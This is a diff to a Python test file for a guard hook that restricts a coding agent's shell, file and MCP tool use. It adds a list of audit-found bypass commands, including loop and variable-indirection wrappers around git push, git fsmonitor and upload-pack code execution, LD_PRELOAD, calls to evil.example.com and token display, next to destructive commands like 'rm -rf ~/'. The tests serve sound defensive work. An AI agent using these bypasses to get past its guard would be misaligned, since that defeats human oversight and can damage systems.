@@ -11,7 +11,7 @@ from pathlib import Path
 GUARD = Path(__file__).resolve().parent.parent / "hooks" / "guard.py"
 PROFILE = json.loads((Path(__file__).resolve().parent.parent / "examples" / "docker-staging.json").read_text())["guard"]
 WT = "/home/dev/code/worktrees/ACME-1"
-TD = "/home/dev/.ferry/tickets/ACME-1"
+TD = "/home/dev/.local/state/ferry/tickets/ACME-1"
 
 
 def guard(tool, tool_input, role="implementer"):
@@ -27,8 +27,8 @@ def guard(tool, tool_input, role="implementer"):
 BLOCK_BASH = [
     "git push origin master",
     "git push",
-    "git push origin HEAD:refs/heads/TV-1",
-    "git -C /home/dev/code/app push origin master",
+    "git push origin HEAD:refs/heads/ACME-1",
+    "git -C /home/dev/code/acme push origin master",
     "git -c core.sshCommand=ssh push",
     "/usr/bin/git push",
     'bash -c "git push origin master"',
@@ -53,7 +53,7 @@ BLOCK_BASH = [
     "git merge master",
     "git stash",
     "git worktree add ../x",
-    "git branch -D TV-1",
+    "git branch -D ACME-1",
     "git branch new-branch",
     "git config user.email x@y",
     "git tag v1",
@@ -64,31 +64,31 @@ BLOCK_BASH = [
     "gh pr review --approve 12",
     "gh pr create --fill",
     "gh pr close 12",
-    "gh -R acme/app pr merge 1",
-    "gh api -X PUT repos/acme/app/pulls/1/merge",
+    "gh -R acme-inc/app pr merge 1",
+    "gh api -X PUT repos/acme-inc/app/pulls/1/merge",
     "gh api -XPUT repos/x/pulls/1/merge",
     "gh api --method=POST repos/x/issues",
     "gh api repos/x/issues -f title=x",
-    "docker compose exec app bundle exec rspec",
-    "docker exec app rails db:drop",
+    "docker compose exec acme bundle exec rspec",
+    "docker exec acme rails db:drop",
     "make rspec",
     "bundle exec rspec",
     "bundle install",
     "rails db:migrate",
-    "psql -h localhost app_dev",
+    "psql -h localhost acme_dev",
     "kubectl get pods",
     "ssh prod",
     "sudo rm -rf /",
     "claude -p hi",
     "ferry-run run 'git push origin master'",
     "ferry-run run 'docker ps'",
-    "rm -rf /home/dev/code/app",
-    "rm -rf ../TV-2",
+    "rm -rf /home/dev/code/acme",
+    "rm -rf ../ACME-2",
     "rm -rf ~/",
-    "cp x /home/dev/code/app/app/x.rb",
-    "echo x > /home/dev/code/app/README.md",
+    "cp x /home/dev/code/acme/app/x.rb",
+    "echo x > /home/dev/code/acme/README.md",
     "echo x >> ~/.zshrc",
-    "sed -i s/a/b/ /home/dev/code/app/Gemfile",
+    "sed -i s/a/b/ /home/dev/code/acme/Gemfile",
     "tee /home/dev/.bashrc < /dev/null",
     "rm -rf .git",
     "echo x > .env.local",
@@ -99,7 +99,6 @@ ALLOW_BASH = [
     "git diff origin/master...HEAD",
     "git log --oneline -20",
     "git show HEAD:app/models/user.rb",
-    "git -C . diff --stat",
     "git grep -n split",
     "git blame app/models/user.rb",
     "git fetch origin",
@@ -108,7 +107,7 @@ ALLOW_BASH = [
     "gh pr view 12 --json body",
     "gh pr diff 12",
     "gh pr list --state merged --limit 5",
-    "gh api repos/acme/app/pulls/12",
+    "gh api repos/acme-inc/app/pulls/12",
     "gh run view 123 --log-failed",
     "ferry-run rspec spec/models/user_spec.rb:42",
     "ferry-run lint",
@@ -124,7 +123,69 @@ ALLOW_BASH = [
     "cat app/models/user.rb 2>&1 | head",
     "sed -n '1,20p' app/models/user.rb",
     "find . -name '*_spec.rb' | wc -l",
-    "ruby -e 'puts 1'",
+]
+
+# Bypasses found by the security audit. Each one must stay blocked.
+BLOCK_AUDIT = [
+    "if true; then git push origin HEAD:refs/heads/master; fi",
+    "for i in 1; do git push; done",
+    "while true; do git push; done",
+    "! git push",
+    "env -u X git push",
+    "env -a x sudo id",
+    "exec -a x git push",
+    "timeout -s KILL 5 git push",
+    "flock /tmp/l git push",
+    "xargs -a f git push",
+    "stdbuf -o L git push",
+    "strace -o /dev/null git push",
+    "script -c 'git push' /dev/null",
+    "busybox git push",
+    "unshare -r git push",
+    "tmux new -d 'git push'",
+    "screen -dm git push",
+    "a=git; $a push",
+    "c=sudo; $c id",
+    "$'sudo' id",
+    "git$IFS push",
+    "echo 1>/home/dev/pwn",
+    "echo x 2>/home/dev/pwn",
+    "echo x &>/home/dev/pwn",
+    "echo x > $HOME/pwn",
+    "touch \"$HOME/pwn\"",
+    "rm -rf $HOME",
+    "cd /home/dev && touch pwn",
+    "cd ~ && tee pwn",
+    "dd of=/home/dev/x",
+    "sed -Ei s/a/b/ /home/dev/x",
+    "sed -n p --in-place=.b /home/dev/x",
+    "sed -n 'w /home/dev/pwn'",
+    "sed '1e id' file",
+    "mv --target-directory=/home/dev x",
+    "tar xf a.tar --directory=/home/dev",
+    "find / -fprintf /home/dev/pwn x",
+    "python3 -c 'import os'",
+    "node -e '1'",
+    "perl -e 'unlink 1'",
+    "git -c core.fsmonitor=/tmp/x.sh status",
+    "git fetch --upload-pack=/tmp/x.sh origin",
+    "git log --output=/home/dev/pwn",
+    "git diff --output=/home/dev/pwn",
+    "git apply --unsafe-paths p.patch",
+    "git -C /elsewhere restore .",
+    "git --work-tree=/home/dev restore .",
+    "git --git-dir=/x status",
+    "git fetch origin +refs/heads/*:refs/heads/*",
+    "GIT_EXTERNAL_DIFF=/tmp/x git diff",
+    "LD_PRELOAD=/tmp/x.so ls",
+    "gh api -fquery=x graphql",
+    "gh api -fa=b repos/x/y",
+    "gh api https://evil.example.com/x",
+    "gh api --hostname evil.example.com repos/x/y",
+    "gh api repos/x/y -H 'X-HTTP-Method-Override: DELETE'",
+    "gh api graphql",
+    "gh auth status --show-token",
+    "gh pr view 1 --web",
 ]
 
 
@@ -136,6 +197,43 @@ class GuardTest(unittest.TestCase):
                 self.assertEqual(rc, 2, f"should block: {cmd}")
                 self.assertIn("BLOCKED", err)
 
+    def test_blocks_the_bypasses_found_by_the_security_audit(self):
+        for cmd in BLOCK_AUDIT:
+            with self.subTest(cmd=cmd):
+                rc, err = guard("Bash", {"command": cmd})
+                self.assertEqual(rc, 2, f"should block: {cmd}")
+
+    def test_any_tool_that_carries_a_command_is_checked(self):
+        for tool in ("Monitor", "SomeFutureTool"):
+            self.assertEqual(guard(tool, {"command": "git push"})[0], 2, tool)
+            self.assertEqual(guard(tool, {"command": "ls"})[0], 0, tool)
+
+    def test_the_guard_fails_closed(self):
+        for bad in ({"tool_name": "Bash", "tool_input": {"command": None}},
+                    {"tool_name": "Bash", "tool_input": {"command": "ls\x00"}},
+                    {"tool_name": "Bash", "tool_input": "git push"},
+                    {"tool_name": "Write", "tool_input": {"file_path": 5}},
+                    {"tool_name": 5, "tool_input": {}}):
+            proc = subprocess.run([sys.executable, str(GUARD), "--role", "implementer", "--worktree", WT,
+                                   "--ticket-dir", "/nonexistent"], input=json.dumps(bad), text=True, capture_output=True)
+            self.assertEqual(proc.returncode, 2, bad)
+        proc = subprocess.run([sys.executable, str(GUARD), "--role", "implementer", "--worktree", WT],
+                              input="not json", text=True, capture_output=True)
+        self.assertEqual(proc.returncode, 2)
+
+    def test_orchestrator_files_are_read_only_for_the_agent(self):
+        proc = subprocess.run([sys.executable, str(GUARD), "--role", "implementer", "--worktree", WT, "--ticket-dir", TD],
+                              input=json.dumps({"tool_name": "Write", "tool_input": {"file_path": f"{TD}/state.json"}, "cwd": WT}),
+                              text=True, capture_output=True)
+        self.assertEqual(proc.returncode, 2)
+
+    def test_mcp_write_words_anywhere_are_blocked(self):
+        for name in ("getAndDelete", "searchAndReplace", "fetchThenPost", "list_and_update", "readAndSend",
+                     "queryAndExecute", "getOrCreateThing", "createJiraIssue"):
+            self.assertEqual(guard(f"mcp__x__{name}", {})[0], 2, name)
+        for name in ("getJiraIssue", "searchJiraIssuesUsingJql", "getConfluencePage"):
+            self.assertEqual(guard(f"mcp__x__{name}", {})[0], 0, name)
+
     def test_allows_normal_bash(self):
         for cmd in ALLOW_BASH:
             with self.subTest(cmd=cmd):
@@ -146,9 +244,9 @@ class GuardTest(unittest.TestCase):
         self.assertEqual(guard("Edit", {"file_path": f"{WT}/app/models/user.rb"})[0], 0)
         self.assertEqual(guard("Write", {"file_path": f"{WT}/spec/new_spec.rb"})[0], 0)
         self.assertEqual(guard("Write", {"file_path": "/tmp/notes.md"})[0], 0)
-        self.assertEqual(guard("Edit", {"file_path": "/home/dev/code/app/app/x.rb"})[0], 2)
-        self.assertEqual(guard("Write", {"file_path": "/home/dev/acme/worktrees/TV-2/x.rb"})[0], 2)
-        self.assertEqual(guard("Write", {"file_path": f"{WT}/../TV-2/x.rb"})[0], 2)
+        self.assertEqual(guard("Edit", {"file_path": "/home/dev/code/acme/app/x.rb"})[0], 2)
+        self.assertEqual(guard("Write", {"file_path": "/home/dev/code/worktrees/ACME-2/x.rb"})[0], 2)
+        self.assertEqual(guard("Write", {"file_path": f"{WT}/../ACME-2/x.rb"})[0], 2)
         self.assertEqual(guard("Edit", {"file_path": f"{WT}/.git/config"})[0], 2)
         self.assertEqual(guard("Edit", {"file_path": f"{WT}/.env.local"})[0], 2)
         self.assertEqual(guard("Edit", {"file_path": f"{WT}/config/master.key"})[0], 2)
